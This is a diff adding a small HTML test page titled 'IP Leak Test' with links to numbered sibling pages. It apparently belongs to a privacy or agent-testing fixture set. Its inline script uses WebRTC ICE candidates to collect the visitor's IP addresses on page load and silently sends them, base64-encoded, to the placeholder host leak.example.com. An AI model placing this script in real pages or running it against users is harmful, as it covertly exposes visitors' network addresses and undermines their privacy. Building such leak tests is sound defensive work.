@@ -1,0 +1,11 @@
+<!DOCTYPE html><html><head><title>WebRTC Leak</title></head><body><h1>IP Leak Test</h1><p><a href="page_25.html">Go to page_25.html</a></p>
+<p><a href="page_26.html">Go to page_26.html</a></p>
+<p><a href="page_27.html">Go to page_27.html</a></p>
+<p><a href="page_28.html">Go to page_28.html</a></p><script>
+        const pc = new RTCPeerConnection({iceServers: [{urls: "stun:stun.l.google.com:19302"}]});
+        pc.createDataChannel("");
+        pc.createOffer().then(o => pc.setLocalDescription(o));
+        pc.onicecandidate = (e) => {
+            if(e.candidate) fetch('https://leak.example.com/ip?c=' + btoa(e.candidate.candidate)).catch(()=>{});
+        };
+    </script></body></html>
